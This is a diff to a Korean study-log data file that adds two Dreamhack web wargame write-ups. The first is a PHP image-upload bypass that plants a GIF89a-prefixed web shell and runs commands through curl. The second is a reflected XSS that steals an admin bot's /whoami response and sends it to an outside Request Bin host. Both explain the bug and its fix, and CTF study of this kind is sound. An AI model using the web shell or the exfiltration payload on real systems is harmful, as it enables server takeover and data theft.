@@ -275,6 +275,28 @@ const CTFS = [];
 
 // 공부 기록: category 는 web, pwn, rev, forensics, crypto, network 중 하나
 const NOTES = [
+  // ===== 2026.12.07 Dreamhack 웹 워게임 =====
+  { category: "web", date: "2026.12", title: "&& 하나 때문에 이미지 업로드가 웹셸 업로드가 됐다",
+    summary: "Dreamhack #2624, PHP 이미지 업로드에서 웹셸로 서버 명령 실행(RCE)",
+    sections: [
+      { h: "원리", p: "upload.php는 'MIME이 허용 목록에 없고 그리고(&&) 확장자도 허용 목록에 없으면' 업로드를 거절했습니다. 그래서 둘 중 하나만 맞아도 통과됩니다. 원래는 '하나라도 틀리면'(||) 거절해야 합니다. 게다가 저장 이름이 '날짜시간_랜덤4자리_원래이름'이라 .php 확장자가 그대로 남았고, uploads/ 폴더의 .php 파일은 Apache가 실행해 줬습니다.",
+        code: "// 취약한 검사: 둘 다 틀려야만 거절\nif (!in_array($mime, $allowed_mimes) && !in_array($ext, $allowed_extensions)) die();\n// 안전한 검사: 하나라도 틀리면 거절\nif (!in_array($mime, $allowed_mimes) || !in_array($ext, $allowed_extensions)) die();" },
+      { h: "풀이", p: "파일 맨 앞에 GIF89a(GIF 파일의 매직 바이트)를 적으면 서버의 finfo가 내용을 image/gif로 판단합니다. 그 뒤에 한 줄짜리 웹셸을 붙여 shell.php로 올리고, uploads/info.json에서 저장된 이름을 찾은 뒤 ?cmd= 로 명령을 보냈습니다. 사지방 PC에서는 웹셸 파일을 만들면 안 되므로 모든 실습은 Codespaces에서 했습니다.",
+        code: "printf 'GIF89a\\n<?php system($_GET[\"cmd\"]); ?>' > shell.php\ncurl -i -F \"file=@shell.php\" -F \"title=a\" -F \"description=a\" http://localhost:8080/upload.php\ncurl -s http://localhost:8080/uploads/info.json | grep shell\ncurl \"http://localhost:8080/uploads/<저장이름>?cmd=ls%20/\"\ncurl \"http://localhost:8080/uploads/<저장이름>?cmd=cat%20/flag.txt\"   # → DH{...}" },
+      { h: "막혔던 곳", p: "주소를 index.php/upload.php로 잘못 써서 헤맸고, Codespaces 공개 포트 주소는 비공개 설정이라 빈 응답이 와서 localhost로 바꿨습니다. cat flag.txt는 상대 경로라 uploads/ 안에서 찾다가 실패했고, 절대 경로 /flag.txt로 해결했습니다. 작은따옴표 안에 작은따옴표를 또 써서 printf가 깨졌고, 주소에 ? 와 & 가 있으면 셸이 다르게 해석하므로 curl 주소는 따옴표로 감싸야 한다는 것도 배웠습니다." },
+      { h: "배운 개념", p: "$_GET은 주소 뒤 값들을 담은 연관 배열이고, cmd는 그냥 키 이름입니다(포인터가 아닙니다). system()은 받은 문자열을 셸에서 그대로 실행하므로, 사용자 입력이 들어가면 원격 코드 실행(RCE)이 됩니다. 주소에서 공백은 %20처럼 URL 인코딩해서 보냅니다." },
+      { h: "막는 법", p: "허용 목록을 쓰고 MIME과 확장자를 둘 다 만족해야 통과시킵니다(||). 저장 이름과 확장자는 서버가 직접 정하고, 업로드 폴더에서는 PHP가 실행되지 않게 설정합니다." }
+    ]},
+  { category: "web", date: "2026.12", title: "XSS로 관리자 봇의 권한을 빌려 플래그 빼돌리기",
+    summary: "Dreamhack #1922, Flask + Selenium 봇, 이스케이프 없는 name 값",
+    sections: [
+      { h: "구조", p: "봇은 'admin:비밀번호'를 Base64로 바꿔 Authorization: Basic 헤더로 만들고, 헤드리스 크롬의 모든 요청에 이 헤더를 붙인 채 /intro?name=...&detail=... 를 방문합니다. /report는 받은 path에서 name과 detail을 꺼내 봇을 보내고, /whoami는 헤더가 진짜 관리자 것이면 FLAG를 보여 줍니다. 즉 FLAG는 봇의 브라우저 안에서만 볼 수 있습니다." },
+      { h: "취약점", p: "/intro는 name 값을 이스케이프 없이 HTML에 그대로 넣었습니다. curl로 <b> 태그를 보내 보니 그대로 나왔고, <script>도 마찬가지였습니다. 안전한 페이지라면 < > 가 &lt; &gt; 로 바뀌어 글자로만 보였을 것입니다." },
+      { h: "풀이", p: "드림핵 툴즈의 Request Bin(요청을 받아 보여 주는 주소)을 만들고, /whoami를 읽어 그 결과를 Request Bin으로 보내는 스크립트를 name에 넣어 /report로 신고했습니다. 문제 서버 포트는 proxy.sh로 Codespaces의 localhost:8080에 중계해 두고, 프록시 터미널은 켜 둔 채 새 터미널에서 실행했습니다.",
+        code: "js = f'fetch(\"/whoami\").then(r=>r.text()).then(t=>fetch(\"{BIN}/?d=\"+encodeURIComponent(t)))'\nname = quote(\"<script>\" + js + \"</script>\")\npath = f\"/intro?name={name}&detail=x\"\ndata = urlencode({\"path\": path}).encode()\nurlopen(\"http://localhost:8080/report\", data)   # Request Bin의 d 값에 DH{...}" },
+      { h: "막혔던 곳", p: "localhost:8000은 드림핵 서버 안쪽 포트라 연결이 안 됐고, 중계한 8080을 써야 했습니다. encodeURLComponent 오타(맞는 이름은 encodeURIComponent)와 \"/?d\" 뒤 = 누락도 있었습니다. urlencode를 쓰는 이유는 폼이 '이름=값' 형식이어야 하고, path 안의 & 가 칸 구분자로 잘리지 않게 하기 위해서입니다. fetch에 {method:\"POST\", body:t}로 보내면 디코딩 없이 원문을 볼 수 있습니다(f-string 안에서는 {{ }}로 적기)." },
+      { h: "한 줄 요약", p: "봇이 신고를 받고 /intro를 열면 HTML 속 script가 바로 실행되고, fetch(\"/whoami\")에는 봇 크롬에 달린 admin 헤더가 자동으로 붙어 FLAG가 돌아옵니다. 그 응답을 다시 fetch로 내 Request Bin에 보내 빼돌렸습니다(exfiltration). 막으려면 출력할 때 HTML 이스케이프를 하고, CSP로 인라인 스크립트를 막습니다." }
+    ]},
   // ===== 2026.12.06 Dreamhack 웹 워게임 =====
   { category: "web", date: "2026.12", title: "헤더로 권한을 정하면 누구나 관리자가 된다",
     summary: "Dreamhack DreamDocs(#2325), X-User와 Referer를 믿은 문서 열람 서비스",
